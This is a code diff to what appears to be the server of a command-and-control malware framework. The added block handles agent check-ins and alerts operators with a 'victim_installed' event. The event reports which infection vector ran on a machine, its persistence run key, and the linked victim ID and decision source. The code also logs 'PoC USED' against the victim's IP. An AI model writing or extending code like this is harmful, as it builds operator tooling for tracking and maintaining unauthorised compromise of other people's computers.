@@ -357,6 +357,32 @@ class ClientHandler(threading.Thread):
                     "peer":    f"{self.addr[0]}:{self.addr[1]}",
                     "message": f"New agent connected from {self.addr[0]}:{self.addr[1]}",
                 })
+            if self.role == "agent" and msg.get("installed"):
+                # Proof-of-PoC: the installer-stamped note rode in on the
+                # agent auth frame — notify operators WHICH vector actually
+                # ran, linked back to the check-in that ordered it.
+                note = msg["installed"]
+                if isinstance(note, str):
+                    try:
+                        note = json.loads(note)
+                    except Exception:
+                        note = {"vector": note}
+                src_ip = self.addr[0]
+                link = next((h for h in _BOOT_HISTORY
+                             if str(h.get("peer", "")).startswith(src_ip)), None)
+                self._broadcast_to_operators({
+                    "event": "victim_installed",
+                    "peer": f"{src_ip}:{self.addr[1]}",
+                    "vector": note.get("vector", "?"),
+                    "runkey": note.get("runkey"),
+                    "victim_id": link["victim_id"] if link else None,
+                    "decision_source": link["source"] if link else None,
+                    "message": f"PoC USED on {src_ip}: {note.get('vector', '?')}"
+                               + (f" (check-in #{link['victim_id']}, decided by {link['source']})"
+                                  if link else ""),
+                })
+                log.info("victim_installed: %s:%s vector=%s", *self.addr,
+                         note.get("vector"))
             log.info("Authenticated: %s:%s  role=%s", *self.addr, self.role)
             self._send({"status": "ok", "message": f"Authenticated as {self.role}"})
             if self.role == "operator":
